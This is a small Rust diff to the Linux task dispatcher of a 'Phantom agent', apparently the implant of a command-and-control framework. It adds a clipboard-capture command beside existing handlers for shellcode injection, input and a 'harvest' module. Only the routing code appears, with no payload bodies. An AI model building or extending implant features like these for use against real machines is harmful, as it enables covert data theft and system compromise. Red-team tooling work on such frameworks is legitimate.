@@ -1,5 +1,6 @@
 //! Linux task execution for the Phantom agent.
 
+mod clipboard;
 mod encode;
 mod filesystem;
 mod harvest;
@@ -139,6 +140,9 @@ pub(crate) async fn execute(
         }
         DemonCommand::CommandInput => {
             input::execute_input(&package.payload, package.request_id, state).await?;
+        }
+        DemonCommand::CommandClipboard => {
+            clipboard::execute_clipboard(&package.payload, package.request_id, state).await?;
         }
         DemonCommand::CommandInjectShellcode => {
             inject::execute_inject_shellcode(package.request_id, &package.payload, state).await?;
